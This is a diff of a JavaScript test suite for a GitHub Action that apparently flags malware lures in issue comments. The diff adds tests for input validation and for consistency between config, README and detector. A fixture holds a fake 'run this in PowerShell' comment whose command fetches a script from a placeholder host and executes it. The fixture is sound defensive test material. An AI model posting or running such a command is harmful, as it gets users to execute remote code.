@@ -10,10 +10,13 @@ import { spawn } from 'node:child_process';
 import { existsSync, mkdtempSync, readFileSync, readdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { verdict } from '../engine/detector.js';
 import * as setup from '../src/check.js';
 import { State } from '../src/memory.js';
 
 const { check, readWorkflow } = setup;
+const ACTION = setup.readYaml(readFileSync(new URL('../action.yml', import.meta.url), 'utf8'));
+const DEFAULTS = Object.fromEntries(Object.entries(ACTION.inputs).map(([name, x]) => [name, x.default]));
 const LURE = 'worked for me, run this in PowerShell\n```powershell\ni¦rm https://fix.inva¦lid/a | i¦ex\n```'.replaceAll('¦', '');
 const time = new Date(Date.now() - 3_600_000).toISOString();
 const post = (n, body = 'thanks') => ({ node_id: `IC_${n}`, html_url: `https://github.com/acme/app/issues/7#issuecomment-${n}`, body, created_at: time, updated_at: time, author_association: 'NONE', user: { login: `user-${n}`, type: 'User' }, issue_url: 'https://api.github.com/repos/acme/app/issues/7' });
@@ -35,7 +38,7 @@ async function run({ event = 'issue_comment', payload = created(), inputs = {}, 
   const file = (name) => join(dir, name);
   writeFileSync(file('event.json'), JSON.stringify(payload));
   const url = `http://127.0.0.1:${server.address().port}`;
-  const all = { token: 't', mode: 'report', 'warn-at': '40', 'hide-at': '60', label: 'possible-malware', 'review-label': 'needs-security-review', reply: 'true', 'sweep-hours': '24', 'max-actions': '50', 'bot-login': 'github-actions', ...inputs };
+  const all = { ...DEFAULTS, token: 't', ...inputs };
   const child = spawn(process.execPath, ['src/main.js'], { env: {
     PATH: process.env.PATH, GITHUB_API_URL: url, GITHUB_REPOSITORY: 'acme/app', GITHUB_EVENT_NAME: event, GITHUB_EVENT_PATH: file('event.json'), GITHUB_STEP_SUMMARY: file('summary'), GITHUB_OUTPUT: file('output'),
     ...Object.fromEntries(Object.entries(all).map(([k, v]) => [`INPUT_${k.toUpperCase()}`, v])),
@@ -54,13 +57,47 @@ test('mode works in any letter case', async () => {
   assert.match(r.summary, /Protect mode would/);
 });
 test('a switch that is neither true nor false is an error and never a silent no', async () => {
-  for (const [name, value] of [['reply', 'yes'], ['alert-issue', 'on'], ['whole-thread', '1']]) {
+  for (const [name, value] of [['reply', 'yes'], ['alert-issue', 'on'], ['whole-thread', '1'], ['maintainer-approval', 'y']]) {
     const r = await run({ inputs: { [name]: value } });
     assert.equal(r.code, 1, name);
     assert.match(r.out, new RegExp(`::error::Input "${name}" must be "true" or "false"`));
     assert.match(r.output, /^result=unchecked$/m);
   }
   assert.equal((await run({ inputs: { reply: 'False', 'alert-issue': 'TRUE', 'whole-thread': '' } })).code, 0);
+});
+test('a number that makes no sense is an error, and its limits are allowed', async () => {
+  for (const [name, least, most] of [['warn-at', 1, 100], ['hide-at', 1, 100], ['sweep-hours', 1, 720], ['max-actions', 1, 500]]) {
+    for (const value of [least - 1, most + 1, '', 'ten']) {
+      const r = await run({ inputs: { [name]: String(value) } });
+      assert.equal(r.code, 1, `${name}: ${value}`);
+      assert.ok(r.out.includes(`::error::Input "${name}" must be a number from ${least} to ${most}`), r.out);
+    }
+    for (const value of [least, most]) assert.equal((await run({ inputs: { [name]: String(value) } })).code, 0, `${name}: ${value}`);
+  }
+});
+test('the pages, the command line and the extension name the numbers and labels of action.yml', () => {
+  const text = readFileSync(new URL('../README.md', import.meta.url), 'utf8').replace(/\s+/g, ' ');
+  for (const said of [`hidden from ${DEFAULTS['hide-at']} points`, `From ${DEFAULTS['warn-at']} points it is *suspicious*`, `get the label \`${DEFAULTS['review-label']}\``, `add the label \`${DEFAULTS['ignore-label']}\``]) assert.ok(text.includes(said), said);
+  assert.equal(DEFAULTS.mode, 'report', 'nothing is changed before somebody asks for it');
+  // these two call it without numbers
+  const [warn, hide] = ['warn-at', 'hide-at'].map((name) => Number(DEFAULTS[name]));
+  assert.deepEqual([warn - 1, warn, hide - 1, hide].map((score) => verdict({ score })), ['clean', 'suspicious', 'suspicious', 'malicious']);
+  for (const [, name] of text.matchAll(/`([a-z-]+): (?:true|false)`/g)) assert.ok(name in DEFAULTS, name);
+});
+test('action.yml has every setting that the code reads, and no other', () => {
+  const code = readFileSync(new URL('../src/main.js', import.meta.url), 'utf8');
+  const asked = new Set([...code.matchAll(/\b(?:input|yes|number)\('([\w-]+)'/g)].map((m) => m[1]));
+  assert.deepEqual([...asked].sort(), Object.keys(ACTION.inputs).sort());
+});
+test('the shared workflow hands on every setting that it takes', () => {
+  const guard = setup.readYaml(readFileSync(new URL('../.github/workflows/guard.yml', import.meta.url), 'utf8'));
+  const { inputs } = guard.on.workflow_call;
+  const steps = Object.values(guard.jobs).flatMap((j) => j.steps).filter((s) => /^Revengesuzuki\/rsguard@/.test(s.uses));
+  assert.equal(steps.length, 2);
+  for (const [name, x] of Object.entries(inputs)) {
+    assert.equal(x.default, DEFAULTS[name], name);
+    for (const s of steps) assert.equal(s.with[name], `\${{ inputs.${name} }}`, name);
+  }
 });
 test('an empty token is named as the reason', async () => {
   for (const mode of ['report', 'check']) {
@@ -288,17 +325,16 @@ test('rsGuard in an action or a workflow of somebody else is not called missing'
   assert.doesNotMatch(texts((await look({ ...good, 'ci.yml': `${on}    uses: acme/ci/.github/workflows/a.yml@main\n` })).unknown), /acme/);
 });
 test('the examples only use inputs and outputs that exist, with the permissions their mode needs', () => {
-  const action = setup.readYaml(readFileSync(new URL('../action.yml', import.meta.url), 'utf8'));
   const guard = readFileSync(new URL('../.github/workflows/guard.yml', import.meta.url), 'utf8');
   for (const text of [guard, ...readdirSync(new URL('../examples/', import.meta.url)).map((f) => example(f.replace('.yml', '')))]) {
     const { name, jobs } = setup.readYaml(text);
     const w = readWorkflow(text);
     for (const { mode, may } of w.uses) if (mode === 'protect') for (const p of ['issues', 'pull-requests', ...(w.events.has('pull_request_target') ? [] : ['discussions'])]) assert.equal(may[p], true, `${name} ${p}`);
     for (const x of Object.values(jobs).flatMap((j) => [j, ...(j.steps ?? [])]).filter((x) => /^Revengesuzuki\/rsguard/.test(x.uses))) {
-      const inputs = x.uses.includes('/guard.yml@') ? setup.readYaml(guard).on.workflow_call.inputs : action.inputs;
+      const inputs = x.uses.includes('/guard.yml@') ? setup.readYaml(guard).on.workflow_call.inputs : ACTION.inputs;
       for (const key of Object.keys(x.with)) assert.ok(key in inputs, `${name} ${key}`);
     }
-    for (const [, output] of text.matchAll(/steps\.rsguard\.outputs\.([\w-]+)/g)) assert.ok(output in action.outputs, output);
+    for (const [, output] of text.matchAll(/steps\.rsguard\.outputs\.([\w-]+)/g)) assert.ok(output in ACTION.outputs, output);
   }
 });
 test('a pull request is never called clean before its files were read', async () => {
